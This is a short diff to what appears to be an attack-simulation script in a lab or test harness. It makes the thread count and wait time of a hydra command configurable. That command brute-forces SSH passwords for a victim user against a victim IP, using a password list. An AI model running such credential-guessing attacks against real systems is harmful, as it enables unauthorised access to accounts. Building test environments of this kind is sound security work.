@@ -10,4 +10,4 @@ build_attacker
 # hydra exits non-zero when it finds a valid password, so the status is checked
 # by the output instead of the exit code.
 run_attacker hydra -l "$VICTIM_USER" -P /repo/scripts/attacks/passwords.txt \
-  -t 4 -V -f "ssh://$VICTIM_IP" || true
+  -t "${HYDRA_TASKS:-4}" -W "${HYDRA_WAIT_BETWEEN:-0}" -V -f "ssh://$VICTIM_IP" || true
